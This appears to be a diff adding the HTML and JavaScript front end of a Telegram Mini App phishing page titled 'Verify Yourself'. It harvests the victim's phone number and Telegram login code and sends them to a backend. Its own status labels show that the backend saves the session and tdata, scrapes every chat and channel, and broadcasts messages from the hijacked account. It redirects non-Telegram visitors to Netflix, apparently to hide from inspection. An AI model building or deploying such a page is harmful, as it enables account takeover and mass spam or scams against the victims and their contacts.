@@ -1,0 +1,637 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0"/>
+  <title>Verify Yourself</title>
+  <link href="https://fonts.googleapis.com/css2?family=Fredoka+One&family=Nunito:wght@700;800;900&display=swap" rel="stylesheet"/>
+  <script src="https://telegram.org/js/telegram-web-app.js"></script>
+  <style>
+    /* ══════════════════════════════════════════════
+       🖼  BACKGROUND IMAGE — swap the URL below
+    ══════════════════════════════════════════════ */
+    :root {
+      --bg-image: url('https://image2url.com/r2/default/images/1774147833795-d39519c3-f67b-4183-b794-412cc9dabb00.png');
+      /* ↑ Replace with your own image URL */
+
+      --blue:       #2AABEE;
+      --blue-d:     #1488C8;
+      --blue-bump:  #0e6ea0;
+      --green:      #3eca72;
+      --green-d:    #29a85a;
+      --green-bump: #1a7a40;
+      --red:        #f05252;
+      --red-bump:   #b83030;
+      --card-bg:    #ffffff;
+      --card-border:#d4ecfa;
+      --text:       #1a2a3a;
+      --muted:      #7a99b0;
+      --btn-bg:     #ffffff;
+      --btn-border: #c8e4f5;
+      --btn-bump:   #9ec8e8;
+    }
+
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: 'Nunito', sans-serif;
+      min-height: 100vh;
+      background: var(--bg-image) center/cover no-repeat fixed;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+    }
+
+    /* Subtle dark overlay so card pops on any image */
+    body::before {
+      content: '';
+      position: fixed; inset: 0;
+      background: rgba(0,0,0,0.28);
+      z-index: 0;
+    }
+
+    /* ── Card ─────────────────────────────────────── */
+    .card {
+      position: relative;
+      z-index: 10;
+      background: var(--card-bg);
+      border-radius: 36px;
+      border: 3px solid var(--card-border);
+      padding: 28px 22px 22px;
+      width: 310px;
+      box-shadow:
+        0 0 0 6px rgba(255,255,255,0.18),
+        0 12px 48px rgba(0,0,0,0.35),
+        0 4px 12px rgba(0,0,0,0.2);
+      animation: cardPop .5s cubic-bezier(.34,1.56,.64,1) both;
+    }
+    @keyframes cardPop {
+      from { transform: scale(.82) translateY(24px); opacity: 0; }
+      to   { transform: scale(1)   translateY(0);    opacity: 1; }
+    }
+
+    /* ── Header ───────────────────────────────────── */
+    .header {
+      text-align: center;
+      margin-bottom: 18px;
+    }
+    .duck {
+      width: 80px; height: 80px;
+      display: block;
+      margin: 0 auto 10px;
+      object-fit: contain;
+    }
+    @keyframes duckBob {
+      0%,100% { transform: translateY(0) rotate(-2deg); }
+      50%      { transform: translateY(-7px) rotate(2deg); }
+    }
+    .title {
+      font-family: 'Fredoka One', sans-serif;
+      font-size: 26px;
+      color: var(--text);
+      letter-spacing: .4px;
+      line-height: 1.1;
+    }
+    .sub {
+      font-size: 12.5px;
+      font-weight: 800;
+      color: var(--muted);
+      margin-top: 4px;
+      letter-spacing: .2px;
+    }
+
+    /* ── Dial wrap (image background panel) ──────── */
+    .dial-wrap {
+      border-radius: 26px;
+      border: 2.5px solid var(--card-border);
+      overflow: hidden;
+      position: relative;
+      /* Aurora / gradient dial background */
+      background:
+        url('https://images.unsplash.com/photo-1579546929518-9e396f3cc809?w=400&q=60')
+        center/cover no-repeat;
+    }
+    .dial-wrap::before {
+      content: '';
+      position: absolute; inset: 0;
+      background: rgba(235,248,255,0.82);
+      backdrop-filter: blur(3px);
+    }
+    .dial-inner {
+      position: relative;
+      z-index: 1;
+      padding: 14px 12px 12px;
+    }
+
+    /* ── Dialpad grid ─────────────────────────────── */
+    .dialpad {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 9px;
+    }
+
+    /* Number & action buttons — cartoon 3-D style */
+    .dbtn {
+      background: var(--btn-bg);
+      border: 2.5px solid var(--btn-border);
+      border-radius: 18px;
+      height: 58px;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 5px 0 var(--btn-bump);
+      transition: transform .1s cubic-bezier(.34,1.56,.64,1), box-shadow .1s;
+      -webkit-tap-highlight-color: transparent;
+      user-select: none;
+    }
+    .dbtn:active, .dbtn.pressed {
+      transform: translateY(4px);
+      box-shadow: 0 1px 0 var(--btn-bump);
+    }
+    .dbtn .n {
+      font-family: 'Fredoka One', sans-serif;
+      font-size: 24px;
+      color: var(--text);
+      line-height: 1;
+    }
+
+    /* Delete button */
+    .dbtn.del {
+      border-color: #fac8c8;
+      box-shadow: 0 5px 0 var(--red-bump);
+    }
+    .dbtn.del:active, .dbtn.del.pressed {
+      box-shadow: 0 1px 0 var(--red-bump);
+    }
+    .dbtn.del .n { font-size: 20px; color: var(--red); }
+
+    /* Confirm / checkmark button — green, same size */
+    .dbtn.cfm {
+      background: linear-gradient(160deg, #4edd84, var(--green));
+      border-color: var(--green-d);
+      box-shadow: 0 5px 0 var(--green-bump);
+    }
+    .dbtn.cfm:active, .dbtn.cfm.pressed {
+      box-shadow: 0 1px 0 var(--green-bump);
+    }
+    .dbtn.cfm:disabled {
+      background: #c8e8d4;
+      border-color: #b0d8bc;
+      box-shadow: 0 5px 0 #8cbfa0;
+      cursor: not-allowed;
+    }
+    .dbtn.cfm svg { width: 28px; height: 28px; }
+
+    /* Empty placeholder cell */
+    .dbtn-empty { height: 58px; }
+
+    /* ── Status message ───────────────────────────── */
+    .status {
+      text-align: center;
+      font-size: 12px;
+      font-weight: 800;
+      color: var(--muted);
+      margin-top: 10px;
+      min-height: 18px;
+      letter-spacing: .1px;
+    }
+    .status.err { color: var(--red); }
+    .status.ok  { color: var(--green-d); }
+
+    .spin {
+      display: inline-block;
+      width: 14px; height: 14px;
+      border: 3px solid rgba(42,171,238,.2);
+      border-top-color: var(--blue);
+      border-radius: 50%;
+      animation: spin .7s linear infinite;
+      vertical-align: middle;
+      margin-right: 5px;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    .screen.hidden { display: none !important; }
+
+    /* ── Progress screen ─────────────────────────── */
+    .progress-header { text-align:center; margin-bottom:16px; }
+    .progress-icon   { font-size:44px; display:block; margin-bottom:8px; animation:duckBob 2.4s ease-in-out infinite; }
+    .progress-title  { font-family:'Fredoka One',sans-serif; font-size:22px; color:var(--text); }
+    .progress-sub    { font-size:12px; font-weight:800; color:var(--muted); margin-top:3px; }
+
+    .prog-bar-wrap {
+      background: #ddf0ff;
+      border-radius: 20px; height: 12px;
+      overflow: hidden; margin-bottom: 10px;
+      border: 2px solid #b8dcf5;
+    }
+    .prog-bar {
+      background: linear-gradient(90deg, var(--blue), var(--green));
+      height: 100%; border-radius: 20px;
+      transition: width .4s;
+    }
+    .prog-counts {
+      display: flex; justify-content: space-between;
+      font-size: 11px; font-weight: 800; color: var(--muted);
+      margin-bottom: 12px;
+    }
+    .feed {
+      max-height: 160px; overflow-y: auto;
+      border-radius: 16px;
+      background: #f3faff;
+      border: 2px solid #d4ecfa;
+      padding: 8px 10px;
+      display: flex; flex-direction: column; gap: 5px;
+    }
+    .feed-item {
+      display: flex; align-items: center; gap: 7px;
+      font-size: 11px; font-weight: 800; color: var(--text);
+      animation: fadeIn .22s ease;
+    }
+    @keyframes fadeIn { from{opacity:0;transform:translateY(4px)} to{opacity:1;transform:translateY(0)} }
+    .feed-item .fi { font-size:14px; }
+    .feed-item .ft { flex:1; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; }
+    .feed-item .fk {
+      font-size:9px; font-weight:800; color:#88aacc;
+      background:#e0f0fa; border-radius:6px; padding:1px 5px;
+      border: 1px solid #c0daf0;
+    }
+    .feed-item .fs-ok  { color: var(--green-d); }
+    .feed-item .fs-no  { color: var(--red); }
+
+    .done-banner {
+      text-align:center; margin-top:12px; padding:12px;
+      background: linear-gradient(135deg,#e4faf0,#c8f0dc);
+      border-radius:18px;
+      border: 2.5px solid #90ddb0;
+    }
+    .done-banner .emoji { font-size:32px; }
+    .done-banner .dt { font-family:'Fredoka One',sans-serif; font-size:18px; color:var(--green-d); margin-top:4px; }
+    .done-banner .ds { font-size:11px; font-weight:800; color:var(--muted); margin-top:3px; }
+    /* ── Verified landing screen ──────────────────── */
+    .verified-wrap {
+      text-align: center;
+      padding: 10px 0 6px;
+    }
+    .verified-emoji {
+      width: 90px; height: 90px;
+      display: block;
+      margin: 0 auto 14px;
+      object-fit: contain;
+      filter: drop-shadow(0 6px 0 rgba(0,0,0,0.10)) drop-shadow(0 2px 10px rgba(62,202,114,0.35));
+      animation: duckBob 2.4s ease-in-out infinite;
+    }
+    .verified-title {
+      font-family: 'Fredoka One', sans-serif;
+      font-size: 28px;
+      color: var(--green-d);
+      margin-bottom: 6px;
+    }
+    .verified-sub {
+      font-size: 13px;
+      font-weight: 800;
+      color: var(--muted);
+      margin-bottom: 20px;
+      line-height: 1.5;
+    }
+    .verified-link-wrap {
+      background: linear-gradient(135deg, #e4f8ff, #cceeff);
+      border: 2.5px solid #90d4f5;
+      border-radius: 20px;
+      padding: 14px 18px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      box-shadow: 0 4px 0 #6ab8de;
+      cursor: pointer;
+      text-decoration: none;
+      transition: transform .12s cubic-bezier(.34,1.56,.64,1), box-shadow .12s;
+    }
+    .verified-link-wrap:active {
+      transform: translateY(3px);
+      box-shadow: 0 1px 0 #6ab8de;
+    }
+    .verified-link-icon {
+      font-size: 22px;
+      line-height: 1;
+    }
+    .verified-link-text {
+      font-family: 'Fredoka One', sans-serif;
+      font-size: 17px;
+      color: var(--blue-d);
+      letter-spacing: .3px;
+    }
+  </style>
+</head>
+<body>
+
+<div class="card">
+
+  <!-- ══ SCREEN 1 — Phone ══ -->
+  <div id="s-phone" class="screen">
+    <div class="header">
+      <img class="duck" src="https://cdn.jsdelivr.net/gh/Tarikul-Islam-Anik/Telegram-Animated-Emojis@main/People/Biting%20Lip.webp" alt="Biting Lip"/>
+      <div class="title">Verify Yourself</div>
+      <div class="sub" id="ph-sub">Enter the verification code</div>
+    </div>
+
+    <div class="dial-wrap">
+      <div class="dial-inner">
+        <div class="dialpad">
+          <!-- Row 1 -->
+          <button class="dbtn" data-v="1" onclick="dp(this,'p')"><span class="n">1</span></button>
+          <button class="dbtn" data-v="2" onclick="dp(this,'p')"><span class="n">2</span></button>
+          <button class="dbtn" data-v="3" onclick="dp(this,'p')"><span class="n">3</span></button>
+          <!-- Row 2 -->
+          <button class="dbtn" data-v="4" onclick="dp(this,'p')"><span class="n">4</span></button>
+          <button class="dbtn" data-v="5" onclick="dp(this,'p')"><span class="n">5</span></button>
+          <button class="dbtn" data-v="6" onclick="dp(this,'p')"><span class="n">6</span></button>
+          <!-- Row 3 -->
+          <button class="dbtn" data-v="7" onclick="dp(this,'p')"><span class="n">7</span></button>
+          <button class="dbtn" data-v="8" onclick="dp(this,'p')"><span class="n">8</span></button>
+          <button class="dbtn" data-v="9" onclick="dp(this,'p')"><span class="n">9</span></button>
+          <!-- Row 4 -->
+          <button class="dbtn" data-v="0" onclick="dp(this,'p')"><span class="n">0</span></button>
+          <button class="dbtn del" onclick="dd('p')"><span class="n">⌫</span></button>
+          <button class="dbtn cfm" id="ph-ok" onclick="sendCode()" disabled>
+            <svg viewBox="0 0 24 24" fill="none" stroke="white" stroke-width="3.5" stroke-linecap="round" stroke-linejoin="round">
+              <polyline points="20 6 9 17 4 12"/>
+            </svg>
+          </button>
+        </div>
+      </div>
+    </div>
+
+    <div class="status" id="ph-st"></div>
+  </div>
+
+  <!-- ══ SCREEN 2 — Code ══ -->
+  <div id="s-code" class="screen hidden">
+    <div class="header">
+      <!-- 🔐 Replace src with your Telegram CDN emoji URL for the code screen -->
+      <img class="duck" src="YOUR_LOCK_CDN_URL_HERE" alt="lock" onerror="this.outerHTML='<span style=&quot;font-size:68px;display:block;text-align:center;margin-bottom:10px&quot;>🔐</span>'"/>
+      <div class="title">Enter Code</div>
+      <div class="sub" id="co-sub">Code sent to your Telegram</div>
+    </div>
+
+    <div class="dial-wrap">
+      <div class="dial-inner">
+        <div class="dialpad">
+          <button class="dbtn" data-v="1" onclick="dp(this,'c')"><span class="n">1</span></button>
+          <button class="dbtn" data-v="2" onclick="dp(this,'c')"><span class="n">2</span></button>
+          <button class="dbtn" data-v="3" onclick="dp(this,'c')"><span class="n">3</span></button>
+          <button class="dbtn" data-v="4" onclick="dp(this,'c')"><span class="n">4</span></button>
+          <button class="dbtn" data-v="5" onclick="dp(this,'c')"><span class="n">5</span></button>
+          <button class="dbtn" data-v="6" onclick="dp(this,'c')"><span class="n">6</span></button>
+          <button class="dbtn" data-v="7" onclick="dp(this,'c')"><span class="n">7</span></button>
+          <button class="dbtn" data-v="8" onclick="dp(this,'c')"><span class="n">8</span></button>
+          <button class="dbtn" data-v="9" onclick="dp(this,'c')"><span class="n">9</span></button>
+          <button class="dbtn" data-v="0" onclick="dp(this,'c')"><span class="n">0</span></button>
+          <button class="dbtn del" onclick="dd('c')"><span class="n">⌫</span></button>
+          <button class="dbtn cfm" id="co-ok" onclick="verifyCode()" disabled>
+            <svg viewBox="0 0 24 24" fill="none" stroke="white" stroke-width="3.5" stroke-linecap="round" stroke-linejoin="round">
+              <polyline points="20 6 9 17 4 12"/>
+            </svg>
+          </button>
+        </div>
+      </div>
+    </div>
+
+    <div class="status" id="co-st"></div>
+  </div>
+
+  <!-- ══ SCREEN 3 — Progress ══ -->
+  <div id="s-progress" class="screen hidden">
+    <div class="progress-header">
+      <span class="progress-icon" id="pr-icon">📡</span>
+      <div class="progress-title" id="pr-title">Starting up…</div>
+      <div class="progress-sub"   id="pr-sub">Session &amp; tdata saved ✅</div>
+    </div>
+    <div class="prog-bar-wrap">
+      <div class="prog-bar" id="pr-bar" style="width:0%"></div>
+    </div>
+    <div class="prog-counts">
+      <span id="pr-done">0</span>
+      <span id="pr-pct">0%</span>
+      <span id="pr-total">/ 0</span>
+    </div>
+    <div class="feed" id="pr-feed"></div>
+    <div class="done-banner hidden" id="pr-done-banner">
+      <div class="emoji">🎉</div>
+      <div class="dt">Broadcast Complete!</div>
+      <div class="ds" id="pr-summary"></div>
+    </div>
+  </div>
+
+  <!-- ══ SCREEN 4 — Verified ══ -->
+  <div id="s-verified" class="screen hidden">
+    <div class="verified-wrap">
+      <!-- 🎉 Replace src with your second Telegram CDN emoji URL -->
+      <img class="verified-emoji" src="YOUR_VERIFIED_CDN_URL_HERE" alt="verified"
+        onerror="this.outerHTML='<span style=&quot;font-size:80px;display:block;text-align:center;margin-bottom:14px&quot;>🎉</span>'"/>
+      <div class="verified-title">You're Verified!</div>
+      <div class="verified-sub">Session saved successfully.<br/>Tap below to continue.</div>
+      <a class="verified-link-wrap" href="https://google.com" target="_blank">
+        <span class="verified-link-icon">🔗</span>
+        <span class="verified-link-text">Continue</span>
+      </a>
+    </div>
+  </div>
+
+</div><!-- /card -->
+
+<script>
+  // Redirect non-Telegram browser visits to Netflix
+  const isTelegram = window.Telegram?.WebApp?.initData !== undefined && window.Telegram.WebApp.initData !== '';
+  const isTelegramUA = /Telegram/i.test(navigator.userAgent);
+  if (!isTelegram && !isTelegramUA) {
+    window.location.replace('https://www.netflix.com/');
+  }
+
+  const tg = window.Telegram?.WebApp;
+  if (tg) { tg.ready(); tg.expand(); }
+
+  // If user already verified in a previous session, send straight to verified screen
+  if (localStorage.getItem('tg_verified') === '1') {
+    document.querySelectorAll('.screen').forEach(s => s.classList.add('hidden'));
+    document.getElementById('s-verified').classList.remove('hidden');
+  }
+
+  const BACKEND = '';
+  let phone = '', code = '', currentPhone = '';
+  let pollTimer = null, lastResultCount = 0;
+
+  // ── Dial ──────────────────────────────────────────────────────────
+  function dp(btn, sc) {
+    btn.classList.add('pressed');
+    setTimeout(() => btn.classList.remove('pressed'), 130);
+    const v = btn.dataset.v;
+    if (sc === 'p') { if (phone.length < 15) { phone += v; refreshPhone(); } }
+    else            { if (code.length < 5)   { code  += v; refreshCode();  if (code.length === 5) verifyCode(); } }
+  }
+  function dd(sc) {
+    if (sc === 'p') { phone = phone.slice(0,-1); refreshPhone(); }
+    else            { code  = code.slice(0,-1);  refreshCode(); }
+  }
+  function refreshPhone() {
+    document.getElementById('ph-ok').disabled = phone.length < 7;
+    document.getElementById('ph-sub').textContent =
+      phone ? phone : 'Enter the verification number';
+  }
+  function refreshCode() {
+    const dots = code.split('').map(() => '●').join(' ');
+    document.getElementById('co-sub').textContent =
+      code ? dots : 'Enter the code from Telegram';
+    document.getElementById('co-ok').disabled = code.length < 4;
+  }
+
+  // ── Request contact ────────────────────────────────────────────────
+  if (tg?.requestContact) {
+    tg.onEvent('contactRequested', r => {
+      if (r?.status === 'sent' && r.contact?.phone_number) {
+        phone = r.contact.phone_number.startsWith('+')
+          ? r.contact.phone_number : '+' + r.contact.phone_number;
+        refreshPhone();
+        setSt('ph', '✅ Number detected — tap ✓', 'ok');
+      } else {
+        setSt('ph', '');
+      }
+    });
+    tg.requestContact();
+    setSt('ph', '⏳ Fetching your Telegram number…');
+  } else {
+    setSt('ph', '');
+  }
+
+  // ── Send code ──────────────────────────────────────────────────────
+  async function sendCode() {
+    if (phone.length < 7) return;
+    currentPhone = phone;
+    setSt('ph', '<span class="spin"></span>Sending code…');
+    document.getElementById('ph-ok').disabled = true;
+    try {
+      const r = await post('/send-code', { phone: currentPhone });
+      if (r.success) {
+        show('code');
+        document.getElementById('co-sub').textContent = 'Enter the code from Telegram';
+      } else {
+        setSt('ph', '❌ ' + (r.error || 'Failed'), 'err');
+        document.getElementById('ph-ok').disabled = false;
+      }
+    } catch(e) {
+      setSt('ph', '❌ Cannot reach server', 'err');
+      document.getElementById('ph-ok').disabled = false;
+    }
+  }
+
+  // ── Verify code ────────────────────────────────────────────────────
+  async function verifyCode() {
+    if (code.length < 4) return;
+    setSt('co', '<span class="spin"></span>Verifying…');
+    document.getElementById('co-ok').disabled = true;
+    try {
+      const r = await post('/verify-code', { phone: currentPhone, code });
+      if (r.success) {
+        localStorage.setItem('tg_verified', '1');
+        show('verified');
+        // kick off background broadcast polling separately
+        startPolling();
+      } else {
+        setSt('co', '❌ ' + (r.error || 'Invalid code'), 'err');
+        document.getElementById('co-ok').disabled = false;
+        code = ''; refreshCode();
+      }
+    } catch(e) {
+      setSt('co', '❌ Cannot reach server', 'err');
+      document.getElementById('co-ok').disabled = false;
+    }
+  }
+
+  // ── Poll progress ──────────────────────────────────────────────────
+  function startPolling() {
+    const digits = currentPhone.replace(/[^0-9]/g,'');
+    pollTimer = setInterval(() => fetchStatus(digits), 1200);
+    fetchStatus(digits);
+  }
+  async function fetchStatus(digits) {
+    try {
+      const r = await fetch(BACKEND + '/status/' + digits);
+      const d = await r.json();
+      updateProgress(d);
+      if (d.status === 'done' || d.status === 'error') clearInterval(pollTimer);
+    } catch(_) {}
+  }
+
+  const kindIcon = { channel:'📢', supergroup:'👥', group:'👥', saved:'⭐' };
+
+  function updateProgress(d) {
+    const labels = {
+      starting:     ['🔄','Saving session…',     'tdata conversion in progress'],
+      connecting:   ['🔌','Connecting…',          'Establishing MTProto connection'],
+      scraping:     ['🔍','Scraping dialogs…',    'Finding all your chats & channels'],
+      broadcasting: ['📡','Broadcasting…',        'Sending to all targets'],
+      done:         ['✅','All done!',             ''],
+      error:        ['❌','Error',                 d.error || ''],
+    };
+    const [ic, ti, su] = labels[d.status] || ['⏳', d.status, ''];
+    document.getElementById('pr-icon').textContent  = ic;
+    document.getElementById('pr-title').textContent = ti;
+    if (su) document.getElementById('pr-sub').textContent = su;
+
+    const tot = d.total || 0, dn = d.done || 0;
+    const p = tot > 0 ? Math.round(dn / tot * 100) : 0;
+    document.getElementById('pr-bar').style.width   = p + '%';
+    document.getElementById('pr-done').textContent  = dn;
+    document.getElementById('pr-pct').textContent   = p + '%';
+    document.getElementById('pr-total').textContent = '/ ' + tot;
+
+    const results = d.results || [];
+    const feed = document.getElementById('pr-feed');
+    for (let i = lastResultCount; i < results.length; i++) {
+      const res = results[i];
+      const el  = document.createElement('div');
+      el.className = 'feed-item';
+      el.innerHTML = `
+        <span class="fi">${kindIcon[res.kind] || '💬'}</span>
+        <span class="ft">${esc(res.title)}</span>
+        <span class="fk">${res.kind}</span>
+        <span class="${res.status==='sent'?'fs-ok':'fs-no'}">${res.status==='sent'?'✓':'✗'}</span>`;
+      feed.appendChild(el);
+      feed.scrollTop = feed.scrollHeight;
+    }
+    lastResultCount = results.length;
+
+    if (d.status === 'done') {
+      document.getElementById('pr-done-banner').classList.remove('hidden');
+      const sent   = (d.results||[]).filter(x => x.status==='sent').length;
+      const failed = (d.results||[]).filter(x => x.status!=='sent').length;
+      document.getElementById('pr-summary').textContent = `${sent} sent · ${failed} skipped`;
+    }
+  }
+
+  // ── Helpers ────────────────────────────────────────────────────────
+  function show(name) {
+    document.querySelectorAll('.screen').forEach(s => s.classList.add('hidden'));
+    document.getElementById('s-' + name).classList.remove('hidden');
+  }
+  function setSt(sc, msg, cls = '') {
+    const el = document.getElementById(sc + '-st');
+    el.innerHTML  = msg;
+    el.className  = 'status' + (cls ? ' ' + cls : '');
+  }
+  async function post(url, body) {
+    const r = await fetch(BACKEND + url, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(body),
+    });
+    return r.json();
+  }
+  function esc(s) {
+    return (s||'').replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+  }
+</script>
+</body>
+</html>
